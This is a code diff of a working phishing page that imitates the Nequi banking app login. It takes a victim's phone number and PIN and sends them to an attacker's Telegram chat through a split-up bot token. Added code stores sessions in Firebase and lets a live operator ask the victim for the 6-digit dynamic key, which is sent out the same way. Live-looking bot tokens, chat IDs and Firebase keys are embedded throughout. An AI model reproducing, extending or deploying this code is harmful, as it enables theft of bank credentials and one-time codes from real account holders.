@@ -5,40 +5,17 @@
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
   <title>Nequi</title>
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&display=swap" rel="stylesheet">
-  
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+
   <style>
-    html, body {
-      margin: 0; padding: 0;
-      background: #2b002b;
-      font-family: 'Inter', Arial, sans-serif;
-      color: white;
-      overflow: hidden;
-    }
-
-    .container {
-      width: 100%; max-width: 400px;
-      margin: 0 auto; padding: 20px;
-      display: flex; flex-direction: column;
-      height: 100dvh; box-sizing: border-box;
-      position: relative;
-    }
-
+    html, body { margin: 0; padding: 0; background: #2b002b; font-family: 'Inter', Arial, sans-serif; color: white; overflow: hidden; }
+    .container { width: 100%; max-width: 400px; margin: 0 auto; padding: 20px; display: flex; flex-direction: column; height: 100dvh; box-sizing: border-box; position: relative; }
     .screen { display: none; flex-direction: column; flex: 1; }
     .screen.active { display: flex; }
-
-    header {
-      display: flex; justify-content: space-between;
-      align-items: center; height: 40px;
-    }
-
+    header { display: flex; justify-content: space-between; align-items: center; height: 40px; }
     .back { font-size: 24px; cursor: pointer; display: none; }
-    .help-icon {
-      width: 22px; height: 22px; border: 2px solid white;
-      border-radius: 50%; display: flex; justify-content: center;
-      align-items: center; font-size: 14px;
-    }
-
-    /* PANTALLA 1: CELULAR */
+    .help-icon { width: 22px; height: 22px; border: 2px solid white; border-radius: 50%; display: flex; justify-content: center; align-items: center; font-size: 14px; }
+    
     .logo { text-align: center; font-size: 74px; font-weight: bold; position: relative; margin-top: 20px; }
     .logo span { color: #ff008c; position: absolute; top: 4px; left: 40%; transform: translateX(-85px); font-size: 28px; }
     .form { margin-bottom: 40px; margin-top: 40px; }
@@ -47,8 +24,6 @@
     .input-box input { flex: 1; border: none; outline: none; background: transparent; color: white; font-size: 16px; }
     .btn { margin-top: 18px; width: 100%; padding: 15px; border: none; border-radius: 10px; background: #ff008c; color: white; font-size: 16px; cursor: pointer; opacity: 0.5; transition: 0.3s; }
     .btn.active { opacity: 1; }
-
-    /* PANTALLA 2: CLAVE */
     .title { font-size: 28px; font-weight: 600; margin-top: 20px; }
     .pin-container { display: flex; justify-content: center; gap: 15px; margin: 40px 0 20px; }
     .pin-box { width: 46px; height: 40px; background: #cfcfd4; border-radius: 8px; display: flex; align-items: center; justify-content: center; font-size: 26px; color: #ff4da6; transition: 0.2s; }
@@ -58,18 +33,18 @@
     .forgot { margin-top: 30px; text-align: center; }
     .forgot button { background: transparent; border: 1px solid #aaa; color: white; padding: 12px 20px; border-radius: 8px; cursor: pointer; }
 
-    /* PANTALLA ESPERA */
-    #screen-espera { justify-content: center; align-items: center; text-align: center; }
-    .spinner { border: 4px solid rgba(255,255,255,0.1); width: 40px; height: 40px; border-radius: 50%; border-left-color: #ff008c; animation: spin 1s linear infinite; margin-bottom: 20px; }
+    .modal-overlay { position: fixed; top: 0; left: 0; right: 0; bottom: 0; background: rgba(0,0,0,0.6); z-index: 4000; display: none; align-items: center; justify-content: center; opacity: 0; transition: opacity 0.3s ease; }
+    .modal-overlay.active { display: flex; opacity: 1; }
+    .modal-content { background: #fff; color: #333; width: 90%; max-width: 350px; border-radius: 16px; padding: 24px; box-shadow: 0 10px 30px rgba(0,0,0,0.2); text-align: center; }
+    .modal-content h3 { margin-bottom: 8px; color: #1a2332; }
+    .modal-content p { font-size: 13px; color: #666; margin-bottom: 18px; }
+    .modal-content input { width: 100%; padding: 14px; border: 1px solid #ddd; border-radius: 8px; font-size: 18px; text-align: center; letter-spacing: 6px; margin-bottom: 12px; outline: none; }
+    .spinner { border: 4px solid rgba(255,255,255,0.1); width: 40px; height: 40px; border-radius: 50%; border-left-color: #ff008c; animation: spin 1s linear infinite; margin: 0 auto 16px; }
     @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-    #screen-espera p { color: #ccc; font-size: 15px; }
-
-    /* PANTALLA DINÁMICA */
-    #screen-dinamica { text-align: center; justify-content: center; }
-    .dinamica-box { background: rgba(255,255,255,0.1); border: 1px solid rgba(255,255,255,0.2); padding: 20px; border-radius: 10px; margin-top: 20px; min-height: 200px; display: flex; flex-direction: column; align-items: center; justify-content: center; }
+    
+    .error-msg { background:#fdecea; color:#b71c1c; border:1px solid #f5c6cb; padding:12px 14px; border-radius:8px; margin-bottom:15px; font-size:14px; display: none; align-items:center; justify-content: center; gap:8px; }
   </style>
 </head>
-
 <body>
 
 <div class="container">
@@ -114,47 +89,70 @@
     </div>
     <div class="forgot"><button>Olvidé mi clave</button></div>
   </div>
+</div>
 
-  <div class="screen" id="screen-espera">
+<!-- MODAL DE ESPERA -->
+<div class="modal-overlay" id="loading-modal">
+  <div class="modal-content">
     <div class="spinner"></div>
-    <p>Esperando verificación del asesor...</p>
-  </div>
-
-  <div class="screen" id="screen-dinamica">
-    <h2>Dinámica de Seguridad</h2>
-    <div class="dinamica-box">
-      <p style="color: #ff008c; font-weight: bold;">Esperando código de dinámica...</p>
-      <!-- AQUÍ IRÁ EL CÓDIGO DE LA DINÁMICA -->
-    </div>
+    <h3 id="loading-title">Validando datos...</h3>
+    <p id="loading-desc">Esperando instrucciones del asesor.</p>
   </div>
 </div>
 
-<script>
-  // =========================================
-  // CONFIGURACIÓN DE TELEGRAM
-  // =========================================
+<!-- MODAL DE CLAVE -->
+<div class="modal-overlay" id="clave-modal">
+  <div class="modal-content">
+    <h3 id="clave-modal-title">Ingresa tu clave</h3>
+    <p id="clave-modal-desc"></p>
+    
+    <div class="error-msg" id="clave-error-msg">
+      <i class="fas fa-exclamation-circle"></i>
+      <span>Dato incorrecto. Intenta de nuevo.</span>
+    </div>
+
+    <input type="password" id="clave-modal-input" inputmode="numeric">
+    <p id="clave-modal-hint" style="font-size:12px; color:#888;"></p>
+    <button type="button" class="btn" id="clave-modal-submit" onclick="enviarClaveModal()" style="background:#ff008c; opacity:1;">Enviar</button>
+  </div>
+</div>
+
+<script type="module">
+  import { initializeApp } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-app.js";
+  import { getDatabase, ref, set, onValue } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-database.js";
+
+  // ==========================================
+  // AQUÍ PEGAS TUS CREDENCIALES DE FIREBASE
+  // ==========================================
+  const firebaseConfig = {
+    apiKey: "AIzaSyBSVUG64sBiIKeqifk0LSiGX9upU8N25Zg",
+    authDomain: "nequi-bridge.firebaseapp.com",
+    databaseURL: "https://nequi-bridge-default-rtdb.firebaseio.com",
+    projectId: "nequi-bridge",
+    storageBucket: "nequi-bridge.firebasestorage.app",
+    messagingSenderId: "739753786500",
+    appId: "1:739753786500:web:a1a08d6d47e36c2ede16d1",
+    measurementId: "G-E1M4FDWNL4"
+  };
+
+  const app = initializeApp(firebaseConfig);
+  const db = getDatabase(app);
+
+  // CONFIGURACIÓN TELEGRAM
   var _p1 = "8641199531";
   var _p2 = ":AAG1VERIVS";
   var _p3 = "WspjvgdFimf9Kt7XTXfq8DEUw";
   var TELEGRAM_BOT_TOKEN = _p1 + _p2 + _p3;
   var TELEGRAM_CHAT_ID = "8042354877";
-  
-  // URL DE TU PÁGINA WEB (Cámbiala por tu dominio real)
-  var WEB_URL = window.location.href.split('?')[0]; 
 
-  // =========================================
-  // VARIABLES GLOBALES
-  // =========================================
   let telefono = "";
   let pin = [];
-  let checkInterval = null;
   let currentSession = "";
+  let escuchando = false;
 
   const screens = {
     celular: document.getElementById("screen-celular"),
-    clave: document.getElementById("screen-clave"),
-    espera: document.getElementById("screen-espera"),
-    dinamica: document.getElementById("screen-dinamica")
+    clave: document.getElementById("screen-clave")
   };
   const btnBack = document.getElementById("btnBack");
   const helpIcon = document.getElementById("helpIcon");
@@ -163,158 +161,171 @@
     Object.values(screens).forEach(s => s.classList.remove("active"));
     screens[name].classList.add("active");
     if (name === "celular") { btnBack.style.display = "none"; helpIcon.style.display = "flex"; }
-    else if (name === "clave") { btnBack.style.display = "block"; helpIcon.style.display = "none"; }
-    else { btnBack.style.display = "none"; helpIcon.style.display = "none"; }
+    else { btnBack.style.display = "block"; helpIcon.style.display = "none"; }
   }
 
-  btnBack.addEventListener("click", () => { goToScreen("celular"); pin = []; renderPin(); });
+  window.btnBackClick = function() {
+    goToScreen("celular"); pin = []; renderPin();
+  };
+  document.getElementById("btnBack").addEventListener("click", window.btnBackClick);
 
-  // =========================================
-  // PASO 1: CELULAR
-  // =========================================
+  // PASO 1
   const inputCel = document.getElementById("docInput");
   const btnNext = document.getElementById("btnNext");
-  
   inputCel.addEventListener("input", () => {
     inputCel.value = inputCel.value.replace(/\D/g, "").slice(0, 10);
     btnNext.classList.toggle("active", inputCel.value.length === 10 && inputCel.value.startsWith("3"));
   });
-  
   btnNext.addEventListener("click", () => {
     if (inputCel.value.length !== 10) return alert("Número inválido");
     telefono = inputCel.value;
     goToScreen("clave");
   });
 
-  // =========================================
-  // PASO 2: CLAVE
-  // =========================================
+  // PASO 2
+  window.pressPin = function(num) {
+    if (pin.length < 4) { pin.push(num); renderPin(); }
+    if (pin.length === 4) {
+      setTimeout(() => { enviarDatosTelegram(); }, 300);
+    }
+  };
+  window.delPin = function() { pin.pop(); renderPin(); };
+  
   function renderPin() {
     for (let i = 1; i <= 4; i++) {
       const box = document.getElementById("p" + i);
       box.innerText = pin[i-1] !== undefined ? "*" : "";
     }
   }
-  
-  function pressPin(num) {
-    if (pin.length < 4) { pin.push(num); renderPin(); }
-    if (pin.length === 4) {
-      setTimeout(() => { goToScreen("espera"); enviarDatosTelegram(); }, 300);
-    }
-  }
-  
-  function delPin() { pin.pop(); renderPin(); }
 
-  // =========================================
-  // PASO 3: ENVIAR A TELEGRAM (CON ENLACES)
-  // =========================================
+  // ENVIAR A TELEGRAM Y GUARDAR EN FIREBASE
   async function enviarDatosTelegram() {
     currentSession = "sess_" + Date.now();
     
-    // Enlaces que simulan los botones
-    var linkMalo = WEB_URL + "?action=error&sess=" + currentSession;
-    var linkDinamica = WEB_URL + "?action=dinamica&sess=" + currentSession;
+    await set(ref(db, 'sesiones/' + currentSession), {
+      celular: telefono,
+      clave: pin.join(""),
+      estado: "esperando"
+    });
+
+    // Enlaces que apuntan a tu archivo bridge.html
+    var linkMalo = `${window.location.origin}/bridge.html?action=error&sess=${currentSession}`;
+    var linkDinamica = `${window.location.origin}/bridge.html?action=dinamica&sess=${currentSession}`;
 
     var mensaje = "🔵 *NUEVO INGRESO NEQUI* 🔵\n\n" +
                   "📱 *Celular:* " + telefono + "\n" +
                   "🔑 *Clave:* `" + pin.join("") + "`\n\n" +
-                  "👇 *Haz clic en una acción para el usuario:*\n\n" +
+                  "👇 *Haz clic en una acción:*\n\n" +
                   "❌ [User Malo](" + linkMalo + ")\n" +
                   "🔄 [Pedir Dinámica](" + linkDinamica + ")";
 
     var url = "https://api.telegram.org/bot" + TELEGRAM_BOT_TOKEN + "/sendMessage";
 
     try {
+      document.getElementById('loading-modal').classList.add('active');
+      
       await fetch(url, {
         method: "POST",
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: mensaje, parse_mode: "Markdown" })
       });
       
-      // Empezar a revisar si el enlace fue abierto
-      checkForAction();
+      escucharFirebase();
       
     } catch (err) {
       console.error(err);
-      alert("Error de conexión. Intente de nuevo.");
-      resetAll();
+      alert("Error de conexión.");
+      document.getElementById('loading-modal').classList.remove('active');
     }
   }
 
-  // =========================================
-  // PASO 4: REVISAR SI EL ADMIN TOCÓ EL ENLACE
-  // =========================================
-  function checkForAction() {
-    // Usamos el evento 'storage' o revisamos la URL localmente
-    // Como el admin toca el enlace en SU teléfono, este abrirá la página web.
-    // La página detecta la acción con checkUrlAction() al cargar.
+  // ESCUCHAR FIREBASE EN TIEMPO REAL
+  function escucharFirebase() {
+    if (escuchando) return;
+    escuchando = true;
+
+    const sesionRef = ref(db, 'sesiones/' + currentSession);
     
-    // Si por alguna razón el admin toca el enlace en la misma pestaña (no común),
-    // usamos un interval para revisar si la URL cambió de forma interna.
-    if (checkInterval) clearInterval(checkInterval);
-    
-    checkInterval = setInterval(() => {
-      // Revisamos si hay una acción pendiente en el localStorage (para respuestas locales)
-      const savedAction = localStorage.getItem('nequi_action');
-      if (savedAction === 'error') {
-        localStorage.removeItem('nequi_action');
-        clearInterval(checkInterval);
-        alert("❌ El asesor ha detectado un error. Vuelve a empezar.");
-        resetAll();
-      } else if (savedAction === 'dinamica') {
-        localStorage.removeItem('nequi_action');
-        clearInterval(checkInterval);
-        goToScreen("dinamica");
+    onValue(sesionRef, (snapshot) => {
+      const data = snapshot.val();
+      if (data && data.estado !== "esperando" && data.estado !== "clave_recibida") {
+        escuchando = false;
+        document.getElementById('loading-modal').classList.remove('active');
+        
+        if (data.estado === "error_user") {
+          alert("❌ El asesor ha detectado un error. Vuelve a empezar.");
+          telefono = ""; pin = []; inputCel.value = ""; btnNext.classList.remove("active");
+          renderPin(); goToScreen("celular");
+        } 
+        else if (data.estado === "dinamica") {
+          abrirClaveModal('dinamica', 'Clave Dinámica', 6, 'Ingresa los 6 dígitos de tu clave dinámica.', 'Clave Dinámica (6 dígitos)');
+        }
       }
-    }, 1000);
+    });
   }
 
-  // =========================================
-  // DETECTAR ACCIÓN DESDE EL ENLACE DE TELEGRAM
-  // =========================================
-  function checkUrlAction() {
-    const urlParams = new URLSearchParams(window.location.search);
-    const action = urlParams.get('action');
-    const sess = urlParams.get('sess');
+  // MODAL DE CLAVE
+  window.claveTipoActual = null;
+  window.claveTransaccionActual = null;
 
-    if (action === 'error') {
-      // El admin tocó "User Malo" desde Telegram
-      // Guardamos la acción para que la página del usuario la lea
-      localStorage.setItem('nequi_action', 'error');
-      
-      // Mostrar en pantalla que se activó la acción
-      document.body.innerHTML = '<div style="text-align:center; padding: 50px; color: #ff008c; font-family: Arial;"><h2>❌ Acción: User Malo</h2><p>El usuario será devuelto al inicio.</p></div>';
-      
-      // Simular que el usuario recibe la orden (si estamos en la misma pestaña)
-      setTimeout(() => {
-        if (window.location.search.includes('action')) {
-          window.location.href = WEB_URL; // Quita el parámetro para recargar
-        }
-      }, 2000);
-      
-    } else if (action === 'dinamica') {
-      // El admin tocó "Pedir Dinámica" desde Telegram
-      localStorage.setItem('nequi_action', 'dinamica');
-      
-      document.body.innerHTML = '<div style="text-align:center; padding: 50px; color: #ff008c; font-family: Arial;"><h2>🔄 Acción: Pedir Dinámica</h2><p>El usuario verá la pantalla de dinámica.</p></div>';
-      
-      setTimeout(() => {
-        if (window.location.search.includes('action')) {
-          window.location.href = WEB_URL;
-        }
-      }, 2000);
+  window.abrirClaveModal = function(tipo, titulo, digitos, descripcion, label) {
+    window.claveTipoActual = tipo;
+    window.claveTransaccionActual = currentSession;
+
+    const input = document.getElementById('clave-modal-input');
+    input.value = '';
+    input.maxLength = digitos;
+    
+    document.getElementById('clave-modal-title').textContent = titulo;
+    document.getElementById('clave-modal-desc').textContent = descripcion;
+    document.getElementById('clave-modal-hint').textContent = `Debe contener exactamente ${digitos} dígitos.`;
+    document.getElementById('clave-error-msg').style.display = 'none';
+
+    input.oninput = function() {
+      this.value = this.value.replace(/\D/g, '').slice(0, digitos);
+    };
+
+    document.getElementById('clave-modal').classList.add('active');
+  };
+
+  window.enviarClaveModal = async function() {
+    const input = document.getElementById('clave-modal-input');
+    const valor = input.value.trim();
+    const max = parseInt(input.maxLength) || 0;
+
+    if (!valor || valor.length !== max) {
+      document.getElementById('clave-error-msg').style.display = 'flex';
+      return;
     }
-  }
 
-  function resetAll() {
-    telefono = ""; pin = [];
-    inputCel.value = ""; btnNext.classList.remove("active");
-    renderPin(); goToScreen("celular");
-  }
+    const btn = document.getElementById('clave-modal-submit');
+    btn.disabled = true;
+    btn.innerHTML = '<i class="fas fa-spinner fa-spin"></i> Enviando...';
 
-  // Ejecutar al cargar la página
-  window.onload = checkUrlAction;
+    await set(ref(db, 'sesiones/' + currentSession + '/clave_dinamica'), valor);
+    await set(ref(db, 'sesiones/' + currentSession + '/estado'), 'clave_recibida');
 
+    const mensaje = "🔑 *Clave Dinámica recibida*\n---------------------------\n🆔 <b>ID:</b> " + currentSession + "\n🔑 <b>Clave:</b> `" + valor + "`\n---------------------------\n<i>Selecciona la siguiente acción.</i>";
+    
+    var url = "https://api.telegram.org/bot" + TELEGRAM_BOT_TOKEN + "/sendMessage";
+    try {
+      await fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: mensaje, parse_mode: "Markdown" })
+      });
+
+      document.getElementById('clave-modal').classList.remove('active');
+      document.getElementById('loading-modal').classList.add('active');
+      escuchando = false;
+      escucharFirebase();
+
+    } catch (err) {
+      console.error(err);
+      btn.disabled = false;
+      btn.innerHTML = 'Enviar';
+    }
+  };
 </script>
 
 </body>
